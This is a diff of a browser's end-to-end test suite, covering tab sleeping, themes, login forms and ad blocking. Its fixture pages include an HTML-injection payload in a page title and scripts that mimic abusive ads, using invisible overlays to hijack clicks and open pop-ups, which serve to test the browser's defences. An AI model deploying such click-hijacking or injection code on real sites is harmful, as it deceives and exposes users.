@@ -21,6 +21,8 @@ const pages = {
   "/": `<title>Home</title><h1>Home page</h1><p>needle one needle two needle</p>`,
   "/second": `<title>Second</title>second`,
   "/evil-title": `<title>&lt;img src=x onerror="document.title='HACKED'"&gt;</title>x`,
+  "/call": `<title>Call</title><script>const a = new RTCPeerConnection(), b = new RTCPeerConnection(); a.onicecandidate = e => b.addIceCandidate(e.candidate); b.onicecandidate = e => a.addIceCandidate(e.candidate); const line = a.createDataChannel("line"); let said = 0; b.ondatachannel = e => { e.channel.onmessage = () => said++; }; setInterval(() => line.readyState === "open" && line.send("."), 100); (async () => { await a.setLocalDescription(); await b.setRemoteDescription(a.localDescription); await b.setLocalDescription(); await a.setRemoteDescription(b.localDescription); })();</script>`,
+  "/meeting": `<title>Meeting</title><iframe src="/second" allow="microphone; camera"></iframe>`,
   "/link": `<title>Link</title><body style="margin:0"><a href="/second" style="display:block;height:100vh">link</a>`,
   "/box": `<title>Box</title><input id="box" autofocus><p style="height:3000px">needle needle`,
   "/box?tall": `<title>Tall</title><input id="box"><p style="height:3000px">tall`,
@@ -30,9 +32,40 @@ const pages = {
   "/busy": `<title>Busy</title><script>window.n = 0; setInterval(() => n++, 50)</script>`,
   "/player": `<title>Player</title><audio id="a" loop src="/tone.wav"></audio><script>navigator.mediaSession.metadata = new MediaMetadata({ title: "A <b>song</b>", artist: "The band" })</script>`,
   "/login": `<title>Login</title><form action="/second"><input id="user" name="user" autocomplete="username"><input id="pass" type="password" name="pass" autocomplete="current-password"><button id="go">Go</button></form>`,
+  "/contact": `<title>Contact</title><form onsubmit="event.preventDefault();history.pushState({},'', '/contact/done');this.replaceWith(document.createTextNode('Done'))"><input id="email" type="email" autocomplete="email"><input id="city" autocomplete="address-level2"><input id="card" name="credit_card"><button id="go">Continue</button></form>`,
+  "/contact-private": `<title>Private contact</title><form action="/second"><input id="email" type="email" autocomplete="email"><button id="go">Go</button></form>`,
+  "/username-step": `<title>Username step</title><form onsubmit="event.preventDefault();location.href='/password-step'"><input id="user" autocomplete="username"><button id="go">Continue</button></form>`,
+  "/password-step": `<title>Password step</title><form onsubmit="event.preventDefault();this.replaceWith(document.createTextNode('Signed in'))"><input id="pass" type="password" autocomplete="current-password"><button id="go">Sign in</button></form>`,
+  "/spa-login": `<title>SPA Login</title><button id="begin">Begin</button><script>document.querySelector('#begin').onclick=()=>{const f=document.createElement('form');f.innerHTML='<input id=user autocomplete=username><input id=pass type=password autocomplete=current-password><button id=go>Sign in</button>';f.onsubmit=e=>{e.preventDefault();history.pushState({},'', '/spa-login/done');f.replaceWith(document.createTextNode('Signed in'))};document.querySelector('#begin').replaceWith(f)}</script>`,
   "/join": `<title>Join</title><form action="/second"><input id="mail" type="email"><input id="one" type="password" autocomplete="new-password"><input id="two" type="password" autocomplete="new-password"></form>`,
   "/many": `<title>Many</title><p>words to find</p><a href="/second">a link</a><br><img src="/dot.png" width="60" height="60"><br><input id="box" value="text">`,
   "/news": `<title>News</title><p>text</p><div class="advert">buy</div><div id="ad_box">buy</div><script>loadedAd = false</script><img src="http://ads.test/pic.png"><script src="http://ads.test/ad.js"></script>`,
+  // Players of the kind that take presses for themselves. Each says how many it took, and plays only when a press gets through.
+  ...Object.fromEntries(Object.entries({
+    counts: `const veil = document.createElement("div"); veil.style = "position:absolute;inset:0;z-index:9"; document.body.append(veil); veil.onclick = () => { took++; window.open("http://pop.test/" + took); if (took >= 5) veil.remove(); };`,
+    checks: `let good = 0; document.addEventListener("click", e => { if (good >= 5) return; e.preventDefault(); e.stopImmediatePropagation(); took++; const w = window.open("http://pop.test/" + took, "_blank"); if (w && !w.closed && w.document) good++; }, true);`,
+    links: `let good = 0; document.addEventListener("mousedown", e => { if (good >= 3) return; took++; good++; const a = document.createElement("a"); a.href = "http://pop.test/a" + took; a.target = "_blank"; document.body.append(a); a.click(); a.remove(); stop = true; }, true); let stop = false; document.addEventListener("click", e => { if (stop && e.target.tagName !== "A") { e.stopImmediatePropagation(); stop = false; } }, true);`,
+    anchor: `const a = document.createElement("a"); a.href = "http://pop.test/x"; a.target = "_blank"; a.style = "position:absolute;inset:0;z-index:9"; document.body.append(a); a.addEventListener("click", () => { took++; });`,
+    unknown: `const veil = document.createElement("div"); veil.style = "position:fixed;inset:0;z-index:9;opacity:0;background:#fff"; document.body.append(veil); veil.onclick = () => { took++; window.open("http://nobody-knows.test/" + took); if (took >= 4) veil.remove(); };`,
+    honest: `const veil = document.createElement("div"); veil.style = "position:absolute;inset:0;z-index:9"; document.body.append(veil); veil.onclick = () => { took++; film.paused ? film.play() : film.pause(); };`,
+  }).map(([name, code]) => ["/player-" + name, `<title>Player ${name}</title><body style="margin:0;overflow:hidden"><video id="film" src="/tone.wav" loop muted style="display:block;width:400px;height:220px;background:#123"></video><script>took = 0; plays = 0; film.addEventListener("play", () => { plays++; }); film.onclick = () => { film.paused ? film.play() : film.pause(); };${name === "honest" ? "film.onclick = null;" : ""}${code}</script>`])),
+  ...Object.fromEntries(["counts", "checks", "links", "anchor", "unknown", "honest"].map(name => ["/watch-" + name, `<title>Watch ${name}</title><body style="margin:0"><script>document.write('<iframe allowfullscreen style="border:0;width:400px;height:220px" src="http://localhost:' + location.port + '/player-${name}"></iframe>')</script>`])),
+  "/watch-above": `<title>Watch above</title><body style="margin:0"><script>took = 0; document.write('<div style="position:relative;width:400px;height:220px"><iframe allowfullscreen style="border:0;width:400px;height:220px" src="http://localhost:' + location.port + '/player-honest"></iframe><div id="lid" style="position:absolute;inset:0;z-index:5"></div></div>'); lid.onclick = () => { took++; window.open("http://pop.test/lid"); };</script>`,
+  // Everything that pages commonly try, to learn whether advertisements are stopped.
+  "/detect": `<title>Detect</title><body><p>text</p><script>said = {}; const later = [];
+    const script = (name, src, more) => later.push(new Promise(done => { const s = document.createElement("script"); s.src = src; s.onload = () => { said[name] = more ? more() : "came"; done(); }; s.onerror = () => { said[name] = "caught"; done(); }; document.head.append(s); }));
+    script("script", "http://ads.test/ads.js"); script("adsense", "http://ads.test/pagead/js/adsbygoogle.js", () => window.adsbygoogle?.loaded === true ? "came" : "caught"); script("films", "http://ads.test/sdkloader/ima3.js", () => typeof google.ima.AdsLoader === "function" ? "came" : "caught");
+    later.push(fetch("http://ads.test/a.json", { mode: "no-cors" }).then(() => { said.fetch = "came"; }, () => { said.fetch = "caught"; }));
+    later.push(fetch("http://ads.test/b.json").then(r => { said.cors = r.ok ? "came" : "caught"; }, () => { said.cors = "caught"; }));
+    later.push(new Promise(done => { const x = new XMLHttpRequest; x.open("GET", "http://ads.test/c"); x.withCredentials = true; x.onload = () => { said.xhr = x.status === 200 ? "came" : "caught"; done(); }; x.onerror = () => { said.xhr = "caught"; done(); }; x.send(); }));
+    later.push(new Promise(done => { const i = new Image; i.onload = () => { said.image = i.naturalWidth ? "came" : "caught"; done(); }; i.onerror = () => { said.image = "caught"; done(); }; i.src = "http://ads.test/banner.png"; }));
+    for (const [name, html] of Object.entries({ bait: '<div class="adsbox" style="position:absolute;left:-9999px;width:50px;height:50px">&nbsp;</div>', point: '<div class="advert2 banner_ad" style="position:absolute;height:1px;width:1px"></div>', box: '<div class="adsbox">&nbsp;</div>' })) { const d = document.createElement("div"); d.innerHTML = html; document.body.append(d); later.push(new Promise(done => setTimeout(() => { const n = d.firstChild; said[name] = n.offsetHeight === 0 || n.offsetParent === null || getComputedStyle(n).display === "none" ? "caught" : "came"; done(); }, 500))); }
+    said.open = window.open.toString() === "function open() { [native code]" + " }" && window.open.name === "open" ? "came" : "caught";
+    Promise.all(later).then(() => { finished = true; });</script>`,
+  "/cards": `<title>Cards</title><body style="margin:0"><div class="display playful" style="position:relative;width:400px;height:220px">A card<a id="card" href="http://other.test/card" target="_blank" style="position:absolute;inset:0"></a></div><div id="tool" style="width:400px;height:200px">A tool</div><script>tool.onclick = e => { e.preventDefault(); took = (window.took ?? 0) + 1; };</script>`,
+  "/wall": `<title>Wall</title><body style="overflow:hidden;height:3000px"><p>the story</p><div id="dark" style="position:fixed;inset:0;background:#000a;z-index:99"></div><div id="wall" style="position:fixed;left:20%;top:20%;width:60%;height:50%;background:#fff;z-index:100"><h2>Ad Blocker Detected</h2>Please disable your ad blocker to continue using this site.</div>`,
+  "/paywall": `<title>Paywall</title><body style="overflow:hidden;height:3000px"><p>the story</p><div id="wall" style="position:fixed;left:20%;top:20%;width:60%;height:50%;background:#fff;z-index:100"><h2>Subscribe to read on</h2>Sign in, or subscribe. Ad blocker detected? Turn it off.</div>`,
+  "/ruled": `<title>Ruled</title><body><script>adsAllowed = false; setTimeout(() => { caught = "adblock found"; }, 50); said = [adsAllowed, typeof caught];</script>`,
   "/film": `<title>Film</title><body style="margin:0"><video id="play" style="display:block;width:400px;height:200px;background:#222"></video><button id="button">Open</button> <a id="link" href="http://other.test/linked" target="_blank">other</a><script>w = null, next = "", then = ""; const pop = () => { w = window.open(next); if (then) setTimeout(() => { w.location = then; then = ""; }, 200); }; play.onclick = pop; button.onclick = pop;</script>`,
   "/shell": `<title>Shell</title><script>document.write('<iframe src="http://localhost:' + location.port + '/inner"></iframe>')</script>`,
   "/inner": `<title>Inner</title>inner<script src="http://ads.test/in-frame.js"></script><script src="/fine.js"></script>`,
@@ -63,7 +96,7 @@ function makeCrx(files, { spoil = false } = {}) {
 // Lists against advertisements, and what was asked for although they name it.
 const seenHosts = [];
 // Releases of Dust as GitHub lists them, signed with a key made for this run.
-let releases = [], releaseFiles = {}, releaseAsks = 0;
+let releases = [], releaseFiles = {}, releaseAsks = 0, onSite = null, counted = [], problems = [], takesProblems = false;
 const maker = generateKeyPairSync("ec", { namedCurve: "P-256" }), makerKey = (j => Buffer.concat([Buffer.from(j.x, "base64url"), Buffer.from(j.y, "base64url")]).toString("base64"))(maker.publicKey.export({ format: "jwk" }));
 function publish(version, notes, { key = maker.privateKey, says = version, spoil = false, program = Buffer.from(`installer of ${version}`) } = {}) {
   const about = Buffer.from(JSON.stringify({ version: says, notes, files: [{ arch: "x64", name: "DustSetup-x64.exe", size: program.length, sha256: createHash("sha256").update(program).digest("hex") }] }));
@@ -71,7 +104,7 @@ function publish(version, notes, { key = maker.privateKey, says = version, spoil
   for (const [name, file] of Object.entries(files)) releaseFiles[`${version}/${name}`] = file;
   releases.unshift({ tag_name: `v${version}`, draft: false, assets: Object.keys(files).map(name => ({ name, browser_download_url: `https://github.example/release/${version}/${name}` })) });
 }
-const lists = { "/list/easylist/easyprivacy.txt": "||follow.test^", "/list/easylist/easylist.txt": "||ads.test^\n||pop.test^$popup\n##.advert\n###ad_box\nwww.youtube.com##+js(json-prune, newAds)\nwww.youtube.com##+js(set, ytInitialPlayerResponse.newAds, undefined)", "/list/StevenBlack/hosts/master/alternates/gambling-only/hosts": "0.0.0.0 lucky.test" };
+const lists = { "/list/easylist/easyprivacy.txt": "||follow.test^", "/list/easylist/easylist.txt": "||ads.test^\n||pop.test^$popup\n##.advert\n##.adsbox\n##.advert2\n##.banner_ad\nfilms.localhost##+js(nowoif)\nlocalhost##+js(set, adsAllowed, true)\nlocalhost##+js(nostif, adblock found)\n###ad_box\nwww.youtube.com##+js(json-prune, newAds)\nwww.youtube.com##+js(set, ytInitialPlayerResponse.newAds, undefined)", "/list/StevenBlack/hosts/master/alternates/gambling-only/hosts": "0.0.0.0 lucky.test" };
 const adRequests = [], leakRequests = [];
 // The search engine's ideas for what is being typed. Some words are answered late.
 const guessed = [];
@@ -97,6 +130,10 @@ const server = createServer((req, res) => {
   }
   if (req.url.startsWith("/range/")) { leakRequests.push({ url: req.url, padding: req.headers["add-padding"] }); return res.end("0018A45C4D1DEF81644B54AB7F969B88D65:10\r\n1E4C9B93F3F0682250B6CF8331B7EE68FD8:99\r\n2DC183F740EE76F27B78EB39C8AD972A757:0"); }
   seenHosts.push(req.headers.host ?? "");
+  if (req.url === "/api/v1/updates/feed") { res.writeHead(onSite ? 200 : 503, { "Content-Type": "application/json" }); return res.end(JSON.stringify(onSite ?? {})); }
+  if (req.url === "/api/v1/metrics/report") { let body = ""; req.on("data", d => { body += d; }); return void req.on("end", () => { counted.push({ method: req.method, allowed: req.headers["x-dust-metrics"], cookie: req.headers.cookie, body: JSON.parse(body) }); res.end("{}"); }); }
+  if (req.url === "/api/v1/problems") { let body = ""; req.on("data", d => { body += d; }); return void req.on("end", () => { if (takesProblems) problems.push({ allowed: req.headers["x-dust-problems"], cookie: req.headers.cookie, agent: req.headers["user-agent"], ...JSON.parse(body) }); res.writeHead(takesProblems ? 200 : 503); res.end("{}"); }); }
+  if (/^\/(whats-new|help)\//.test(req.url)) { res.writeHead(200, { "Content-Type": "text/html" }); return res.end("<title>On the website</title>"); }
   if (req.url.startsWith("/repos/")) { releaseAsks++; res.writeHead(200, { "Content-Type": "application/json" }); return res.end(JSON.stringify(releases)); }
   if (req.url.startsWith("/release/")) { const file = releaseFiles[decodeURIComponent(req.url.slice(9))]; res.writeHead(file ? 200 : 404); return res.end(file); }
   if (req.url.startsWith("/list/")) { res.writeHead(lists[req.url] ? 200 : 404); return res.end(lists[req.url]); }
@@ -125,8 +162,10 @@ const base = `http://127.0.0.1:${port}`;
 
 const wantedPart = Number(process.argv.find(a => a.startsWith("--part="))?.slice(7) ?? 0);
 let debugPort, child;
+const freePort = () => new Promise((ok, no) => { const s = net.createServer(); s.once("error", no); s.listen(0, "127.0.0.1", () => { const { port } = s.address(); s.close(() => port < 65000 ? ok(port) : freePort().then(ok, no)); }); });
 async function launch(...more) {
-  debugPort = 9400 + 100 * (wantedPart || 0) + Math.floor(Math.random() * 50); // parts run at the same time
+  const launchAt=Date.now();
+  debugPort = await freePort(); // parts run at the same time
   child = spawn(exe, ["--data-dir", dir, ...more], { env: { ...process.env, ...(withKeys ? {} : { BROWSER_TEST_BACKGROUND: "1", BROWSER_TEST_STORE: base, BROWSER_TEST_UPDATE_KEY: makerKey, BROWSER_TEST_HOME: path.join(dir, "home"), BROWSER_TEST_MOUSE: path.join(dir, "mouse"), BROWSER_TEST_LEFT: String(5000 + 3000 * wantedPart), BROWSER_TEST_SLEEP_MS: process.env.BROWSER_TEST_SLEEP_MS ?? "3600000" }), BROWSER_TEST_ARGUMENTS:
     `--remote-debugging-port=${debugPort} --host-resolver-rules="MAP silent.test:443 127.0.0.1:${silentPort},MAP www.google.com:443 127.0.0.1:${port},MAP *.test 127.0.0.1:${port}"` } });
   const mine = child;
@@ -134,6 +173,7 @@ async function launch(...more) {
   mine.on("exit", code => { if (!mine.stopping) console.log(`      BROWSER EXITED with code ${code}`); });
   await until("window ready", async () => (await uis()).length === 1 && await run(await ui(), "!!state && state.type === \"state\""), 15000);
   await until("menus ready", async () => run(await popup(), "document.readyState === 'complete' && typeof shows === 'object'"), 15000);
+  if(wantedPart===21) console.log(`      ready after ${Date.now()-launchAt} ms`);
 }
 const targets = async () => { try { return (await (await fetch(`http://127.0.0.1:${debugPort}/json`, { signal: AbortSignal.timeout(3000) })).json()).filter(t => t.type === "page"); } catch { return []; } };
 const everything = async () => { try { return await (await fetch(`http://127.0.0.1:${debugPort}/json`, { signal: AbortSignal.timeout(3000) })).json(); } catch { return []; } };
@@ -179,9 +219,16 @@ async function run(target, expression, options = {}) {
 }
 // Pictures to look at, only when a folder is given for them.
 const shot = async (name, target) => { if (!process.env.DUST_SHOTS) return; await sleep(400); const r = await cdp(target ?? await ui(), "Page.captureScreenshot", { format: "png" }); fs.writeFileSync(path.join(process.env.DUST_SHOTS, name + ".png"), Buffer.from(r.result.data, "base64")); };
-const shotPopup = async name => shot(name, await popup());
+const shotPopup = async name => {
+  if(!process.env.DUST_SHOTS)return;
+  const target=await popup();await sleep(150);
+  const clip=await run(target,'(r=>({x:0,y:0,width:Math.ceil(r.right),height:Math.ceil(r.bottom),scale:1}))(root.getBoundingClientRect())');
+  const result=await cdp(target,"Page.captureScreenshot",{format:"png",clip});fs.writeFileSync(path.join(process.env.DUST_SHOTS,name+".png"),Buffer.from(result.result.data,"base64"));
+};
 let front = 0; // which window
 const ui = async () => (await uis())[front];
+/** The windows that someone sees. A Dust that waits has its next one made already. */
+const seenUis = async () => { const all = await uis(), hidden = await Promise.all(all.map(t => run(t, "document.hidden").catch(() => true))); return all.filter((_, i) => !hidden[i]); };
 const state = async () => run(await ui(), "state");
 const send = async (cmd, data = {}) => run(await ui(), `send(${JSON.stringify(cmd)}, ${JSON.stringify(data)})`);
 const click = async selector => { await sleep(650); return run(await ui(), `document.querySelector(${JSON.stringify(selector)}).click()`); };
@@ -224,6 +271,13 @@ async function test(name, body) {
 const stop = async () => { child.stopping = true; 
   const mine = child, over = mine.exitCode !== null || mine.signalCode !== null ? Promise.resolve() : new Promise(r => mine.once("exit", r));
   try { execFileSync("taskkill", ["/PID", mine.pid, "/T", "/F"], { stdio: "ignore" }); } catch {}
+  // Kill every host of this exact temporary root, including reparented profiles.
+  try {
+    const literal=s=>"'"+s.replaceAll("'","''")+"'";
+    const script=`@(Get-CimInstance Win32_Process -Filter "Name='dust.exe'" | Where-Object { $_.ExecutablePath -eq ${literal(exe)} -and $_.CommandLine.IndexOf(${literal(dir)}, [StringComparison]::OrdinalIgnoreCase) -ge 0 } | ForEach-Object { $_.ProcessId }) | ConvertTo-Json -Compress`;
+    const ids=JSON.parse(execFileSync("powershell",["-NoProfile","-Command",script],{encoding:"utf8",windowsHide:true}).trim()||"[]");
+    for(const id of [ids].flat())try{execFileSync("taskkill",["/PID",String(id),"/T","/F"],{stdio:"ignore",windowsHide:true})}catch{}
+  } catch {}
   sockets.clear(); await Promise.race([over, sleep(10000)]); await released();
 };
 // The engine holds this file as long as it runs. A new Dust must not start before the old engine has gone.
@@ -547,7 +601,7 @@ if (withKeys) {
     await send("show_downloads"); await until("in the list too", async () => run(await ui(), `[...document.querySelectorAll("#files button")].map(b => b.textContent).join()`).then(t => t.includes("Keep,Discard")));
     await clickText("Keep");
     await until("done", async () => (await state()).downloads.find(x => x.name === d.name)?.done); same(fs.readFileSync(path.join(downloads, d.name), "utf8"), "harmless text", "the file");
-    await until("the empty tab closes once answered", async () => (await state()).tabs.length === count);
+    await until("the empty tab closes once answered, and the list stays in its own", async () => { const s = await state(); return s.tabs.length === count + 1 && s.view === "downloads"; }); await send("close_view"); await until("as before", async () => (await state()).tabs.length === count);
   });
   await test("closing a tab lets its download continue; cancel stops it", async () => {
     await send("new_tab");
@@ -1005,6 +1059,9 @@ if (withKeys) {
     await send("tab_menu", { id: box, x: 20, y: 20 }); await popupOpen("Pin"); await pick("Pin");
     await send("shortcut", { name: "new_tab" });
     const tab = async id => (await state()).tabs.find(t => t.id === id);
+    await go(base + "/call", "Call"); const call = (await state()).active, line = await site("/call"); await until("connected", async () => await run(line, "said") > 3); await send("select_tab", { id: box }); await sleep(4500);
+    const before = await run(line, "said"); await sleep(2500); same([(await tab(call)).asleep, await run(line, "said") > before], [false, true], "a call without sound goes on"); await send("close_tab", { id: call });
+    await send("shortcut", { name: "new_tab" }); await go(base + "/meeting", "Meeting"); const meeting = (await state()).active; await send("select_tab", { id: box }); await sleep(4500); same((await tab(meeting)).asleep, false, "nor does a page with a call in a frame"); await send("close_tab", { id: meeting });
     await until("asleep", async () => (await tab(busy)).asleep, 12000);
     await sleep(800); same((await tab(box)).asleep, false, "pinned");
     await send("select_tab", { id: busy }); await until("awake", async () => !(await tab(busy)).asleep);
@@ -1014,37 +1071,46 @@ if (withKeys) {
   await test("a page that slept for long is closed if nothing is lost, and comes back to its place", async () => {
     await stop(); process.env.BROWSER_TEST_SLEEP_MS = "700"; process.env.BROWSER_TEST_PUT_AWAY_MS = "1500"; await launch();
     const open = async (address, title) => { await send("go", { text: base + address, new_tab: true }); await until(title, async () => { const s = await state(); return !s.loading && s.tabs.find(t => t.id === s.active).title === title; }); return (await state()).active; };
-    const tall = await open("/box?tall", "Tall"), typed = await open("/box?typed", "Typed"), stepped = await open("/second", "Second"); await go(base + "/icon", "Icon");
+    const tall = await open("/box?tall", "Tall"), typed = await open("/box?typed", "Typed"), stepped = await open("/second", "Second"); await go(base + "/link", "Link");
     await send("select_tab", { id: typed }); await until("typed", async () => run(await site("/box?typed"), `document.getElementById("box").value = "a long letter"; true`));
     await send("select_tab", { id: tall }); await until("scrolled", async () => run(await site("/box?tall"), `document.visibilityState === "visible" && (scrollTo(0, 900), scrollY === 900)`));
     const visits = () => JSON.parse(fs.readFileSync(path.join(dir, "history.json"), "utf8")).filter(p => p.url.endsWith("/box?tall")).length, before = visits();
-    await send("shortcut", { name: "new_tab" }); await until("closed", async () => !(await site("/box?tall")), 12000); await sleep(1500);
-    same([!!(await site("/box?typed")), !!(await site("/icon"))], [true, true], "pages with something to lose");
+    // What the site keeps for this tab, and the way back, come back too.
+    await send("select_tab", { id: stepped }); await until("kept", async () => run(await site("/link"), `document.visibilityState === "visible" && (sessionStorage.setItem("signed", "in \\" </script>"), true)`));
+    await send("shortcut", { name: "new_tab" }); await until("closed", async () => !(await site("/box?tall")) && !(await site("/link")), 12000); await sleep(1500);
+    same(!!(await site("/box?typed")), true, "a page with something to lose");
+    await send("shortcut", { name: "settings" }); await until("settings", async () => run(await ui(), `!!$("options")`)); await run(await ui(), `openSection("tabs")`); await until("the memory", async () => /Dust uses \d+ MB\. Closed pages of sleeping tabs: [23]\. They gave back about \d+ MB\./.test(await run(await ui(), `$("memory-now").textContent`)), 8000); console.log("      " + await run(await ui(), `$("memory-now").textContent`)); await shot("memory"); await send("close_view");
     const tab = (await state()).tabs.find(t => t.id === tall); same([tab.title, tab.asleep], ["Tall", true], "its tab");
     await send("select_tab", { id: tall }); await until("back in its place", async () => run(await site("/box?tall"), "scrollY === 900"));
     await until("loaded", async () => { const s = await state(); return s.address === base + "/box?tall" && s.tabs.find(t => t.id === tall).title === "Tall" && !s.loading; }); same(visits(), before, "visits in the history");
-    await send("select_tab", { id: stepped }); await until("the way back", async () => (await state()).can_back);
+    await send("select_tab", { id: stepped }); await until("the way back", async () => (await state()).can_back); same(await until("its own store", async () => run(await site("/link"), `sessionStorage.getItem("signed")`)), 'in " </script>', "kept for the tab");
+    await run(await site("/link"), `sessionStorage.clear(); location.reload()`); await sleep(700); same(await run(await site("/link"), "sessionStorage.length"), 0, "what the site throws away stays away");
+    const at = async (address, back, forward) => { await until(address, async () => { const s = await state(); return s.address === base + address && !s.loading; }); const s = await state(); same([s.can_back, s.can_forward], [back, forward], address); };
+    await send("shortcut", { name: "back" }); await at("/second", false, true); await send("shortcut", { name: "forward" }); await at("/link", true, false);
+    await send("shortcut", { name: "back" }); await at("/second", false, true); await go(base + "/icon", "Icon"); await at("/icon", true, false);
     delete process.env.BROWSER_TEST_PUT_AWAY_MS;
   });
   part = 4;
   const css = async (selector, what) => run(await ui(), `getComputedStyle(document.querySelector(${JSON.stringify(selector)}))[${JSON.stringify(what)}]`);
   const seen = async (what, expression) => until(what, async () => run(await ui(), expression));
-  const setLook = async change => run(await ui(), `setLook(look => { ${change} })`);
+  // The frame is one gradient behind the row of tabs, the bar and the page. This is the colour it starts with.
+const frame = async t => run(t ?? await ui(), `(n => { n.style.color = "var(--strip)"; document.body.append(n); const c = getComputedStyle(n).color; n.remove(); return c; })(document.createElement("i"))`);
+const setLook = async change => run(await ui(), `setLook(look => { ${change} })`);
   const panel = async name => { if ((await state()).panel !== name) await send("panel", { name }); await until("panel " + name, async () => (await state()).panel === name); };
   await test("a colour changes the whole browser, menus too, and private windows keep theirs", async () => {
-    const before = await css("#strip", "backgroundColor");
+    const before = await frame();
     await setLook(`look.style.color = "#c7403c"`);
-    const red = await until("other colour", async () => { const c = await css("#strip", "backgroundColor"); return c !== before && c; });
+    const red = await until("other colour", async () => { const c = await frame(); return c !== before && c; });
     await click("#menu"); await popupOpen("New tab");
-    const [bar, menu] = [await css("#chrome", "backgroundColor"), await run(await popup(), "getComputedStyle(document.body).backgroundColor")];
+    const [bar, menu] = [await run(await ui(), `(n => { n.style.color = "var(--bar)"; document.body.append(n); const c = getComputedStyle(n).color; n.remove(); return c; })(document.createElement("i"))`), await run(await popup(), "getComputedStyle(document.body).backgroundColor")];
     same(menu, bar, "menu colour"); await popupKey("Escape", 27); await popupGone();
     const known = (await uis()).map(t => t.id);
     await send("shortcut", { name: "private_window" });
     const other = await until("private window", async () => { const t = (await uis()).find(t => !known.includes(t.id)); return t && await run(t, "!!state") && t; });
-    same(await run(other, `getComputedStyle(document.querySelector("#strip")).backgroundColor`), "rgb(23, 19, 42)", "private");
+    same(await frame(other), "rgb(36, 26, 63)", "private");
     await run(other, `send("close")`).catch(() => {}); await until("closed", async () => (await uis()).length === known.length);
     await setLook(`look.style.color = null`);
-    await until("back", async () => (await css("#strip", "backgroundColor")) === before);
+    await until("back", async () => (await frame()) === before);
     if (red === before) throw new Error("no change");
   });
   await test("the Customize panel sets every part, and a theme can be saved and used again", async () => {
@@ -1052,16 +1118,16 @@ if (withKeys) {
     await until("light controls", async () => (await css("html", "colorScheme")) === "light");
     await panel("customize");
     await run(await ui(), `(i => { i.value = "#204060"; i.dispatchEvent(new Event("input", { bubbles: true })); i.dispatchEvent(new Event("change", { bubbles: true })); })(document.querySelector('[data-part="strip"]'))`);
-    await until("tab row", async () => (await css("#strip", "backgroundColor")) === "rgb(32, 64, 96)");
+    await until("tab row", async () => (await frame()) === "rgb(32, 64, 96)");
     await until("readable names", async () => { const c = (await css("#new-tab", "color")).match(/\d+/g); return Number(c[0]) > 120; });
     await run(await ui(), `$("theme-name").value = "Mine"; $("save-theme").click()`);
     await seen("saved", `state.look.saved.length === 1`);
     await clickText("Back to Dust's own look");
-    await until("normal", async () => (await css("#strip", "backgroundColor")) === "rgb(231, 228, 224)");
+    await until("normal", async () => (await frame()) === "rgb(223, 229, 250)");
     await run(await ui(), `document.querySelector('[data-theme="Mine"]').click()`);
-    await until("used again", async () => (await css("#strip", "backgroundColor")) === "rgb(32, 64, 96)");
+    await until("used again", async () => (await frame()) === "rgb(32, 64, 96)");
     await stop(); await launch();
-    await until("kept", async () => (await css("#strip", "backgroundColor")) === "rgb(32, 64, 96)");
+    await until("kept", async () => (await frame()) === "rgb(32, 64, 96)");
     await setLook(`look.style.light = {}; look.saved = []`);
   });
   await test("a panel opens beside the website, which gets narrower and stays usable", async () => {
@@ -1070,7 +1136,7 @@ if (withKeys) {
     await panel("history");
     const narrow = await until("narrower", async () => { const n = await run(await site("/link"), "innerWidth"); return n < wide && n; });
     const width = await run(await ui(), `$("panel").offsetWidth`);
-    if (Math.abs(wide - narrow - width) > 2) throw new Error(`${wide} - ${narrow} is not ${width}`);
+    if (Math.abs(wide - narrow - width - 8) > 2) throw new Error(`${wide} - ${narrow} is not ${width} and the gap`);
     await seen("the page in the list", `[...document.querySelectorAll("#panel .row")].some(r => r.textContent.includes("Link"))`);
     await click("#panel-close");
     await until("wide again", async () => (await run(await site("/link"), "innerWidth")) === wide);
@@ -1252,7 +1318,7 @@ if (withKeys) {
     await stop(); await launch();
     same((await state()).favorites.length, 1, "bookmarks of the first");
     send("profile_delete", { id: p.id }); await popupOpen("Delete"); await sleep(500); await pick("Delete profile");
-    await until("deleted", async () => (await state()).profiles.length === 1 && !fs.existsSync(path.join(dir, "Profiles", p.id)));
+    await until("deleted", async () => (await state()).profiles.length === 1 && !fs.existsSync(path.join(dir, "Profiles", p.id))).catch(async e => { throw new Error(`${e.message}: ${(await state()).notice}`); });
     await send("shortcut", { name: "favorite" });
   });
   await test("the homepage can show the person's own picture, and hide its parts", async () => {
@@ -1306,7 +1372,7 @@ if (withKeys) {
     await send("tools_size", { size: Math.round(420 * scale) }); await until("smaller", async () => Math.abs((await state()).tools.width - 420 * scale) < 3); await until("fits again", fits);
     await click("#tools-bottom"); await until("below", async () => (await state()).tools.side === "bottom" && await inner("/link", "innerWidth") === wide && await inner("/link", "innerHeight") < tall - 100); await until("fits below", fits);
     await click("#tools-right"); await until("beside", async () => (await state()).tools.side === "right");
-    await send("panel", { name: "history" }); await until("next to a panel", async () => await run(await ui(), `Math.abs($("tools").getBoundingClientRect().right - $("panel").getBoundingClientRect().left) < 2`)); await send("panel", { name: null });
+    await send("panel", { name: "history" }); await until("next to a panel", async () => await run(await ui(), `Math.abs($("tools").getBoundingClientRect().right - $("panel").getBoundingClientRect().left) < 10`)); await send("panel", { name: null });
     await send("new_tab"); await until("only in their tab", async () => !(await state()).tools);
     await send("close_tab", { id: (await state()).active }); await until("back", async () => (await state()).tools);
     await click("#tools-close"); await until("closed", async () => !(await state()).tools && !(await toolsPage()) && await inner("/link", "innerWidth") === wide);
@@ -1608,7 +1674,7 @@ if (withKeys) {
     same([(await state()).settings.focus_hush, (await state()).settings.focus_minutes], [true, 0], "remembered"); await send("tab_action", { id: (await state()).active, action: "close_others" });
   });
   await test("lists, ticks, switches and choices are the same parts everywhere, and work with the keys", async () => {
-    const key = async (t, key, code) => { for (const type of ["keyDown", "keyUp"]) await cdp(t, "Input.dispatchKeyEvent", { type, key, code: key === " " ? "Space" : key, windowsVirtualKeyCode: code, ...(type === "keyDown" && key === " " ? { text: " " } : {}) }); }, odd = `[...document.querySelectorAll("select, input[type=checkbox]:not(.switch), .switch, .flip, .segments")].filter(n => n.matches("select") ? getComputedStyle(n).appearance !== "base-select" || n.offsetHeight !== 34 : n.matches(".segments") ? n.offsetHeight !== 34 : n.matches(".switch, .flip") ? n.offsetWidth !== 38 : getComputedStyle(n).appearance !== "none").map(n => n.outerHTML.slice(0, 80))`;
